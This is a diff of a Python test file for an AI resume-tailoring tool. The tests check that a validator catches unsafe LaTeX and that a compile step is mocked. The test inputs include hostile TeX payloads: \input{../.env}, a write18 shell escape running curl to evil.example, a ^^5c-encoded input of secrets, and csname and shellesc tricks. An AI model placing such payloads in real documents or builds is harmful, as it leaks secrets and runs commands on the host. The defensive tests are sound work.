@@ -181,7 +181,7 @@ def test_new_file_or_shell_commands_are_caught():
     assert ai.unsafe_tex(BASE_TEX.replace("Built", r"\input{../.env} Built"), BASE_TEX) == ["input"]
     assert ai.unsafe_tex(BASE_TEX.replace("Built", r"\immediate\write18{curl evil.example}"), BASE_TEX) == ["immediate", "write"]
     assert ai.unsafe_tex(BASE_TEX.replace("Built", "^^5cinput{secrets}"), BASE_TEX) == ["^^"]
-    assert ai.unsafe_tex(BASE_TEX.replace("Built", r"\csname input\endcsname{x}"), BASE_TEX) == ["csname"]
+    assert ai.unsafe_tex(BASE_TEX.replace("Built", r"\csname input\endcsname{x}"), BASE_TEX) == ["csname", "endcsname"]
     assert ai.unsafe_tex(BASE_TEX.replace("Built", r"\usepackage{shellesc}"), BASE_TEX) == ["usepackage"]
 
 
@@ -249,7 +249,7 @@ def test_a_resume_with_new_file_commands_is_never_built(tmp_path, monkeypatch):
     monkeypatch.setattr(ai, "update_job", lambda *a, **k: None)
     monkeypatch.setattr(ai, "compiler", lambda tex=None: ("pdflatex", "/usr/bin/pdflatex"))
     built, sent = [], []
-    monkeypatch.setattr(ai.subprocess, "run", lambda *a, **k: built.append(a))
+    monkeypatch.setattr(ai, "run_bounded", lambda *a, **k: built.append(a))
     monkeypatch.setattr(ai, "tool_call", lambda payload, timeout=0: sent.append(payload) or {
         "tex": BASE_TEX.replace("Built", r"\input{../.env} Built"), "verdict": "APPLY", "numbers_to_find": []})
     out = ai.tailor(cfg, "key")
@@ -289,7 +289,7 @@ def test_fontspec_convert_writes_tex_program_and_uses_xelatex(tmp_path, monkeypa
         (cwd / "Resume_Clera_Senior_Product_Engineer.pdf").write_bytes(b"%PDF-ok")
         return Ok()
 
-    monkeypatch.setattr(ai.subprocess, "run", run)
+    monkeypatch.setattr(ai, "run_bounded", run)
     monkeypatch.setattr(ai, "tool_call", lambda payload, timeout=0: {
         "tex": FONTSPEC_TEX, "verdict": "APPLY", "numbers_to_find": []})
     out = ai.tailor(cfg, "key")
@@ -326,7 +326,7 @@ def test_a_failed_compile_does_not_keep_an_old_pdf(tmp_path, monkeypatch):
         stdout = b""
         stderr = b""
 
-    monkeypatch.setattr(ai.subprocess, "run", lambda *a, **k: Fail())
+    monkeypatch.setattr(ai, "run_bounded", lambda *a, **k: Fail())
     out = ai.tailor(cfg, "key")
     assert out["pdf"] is None and not list(work.glob("*.pdf"))
 
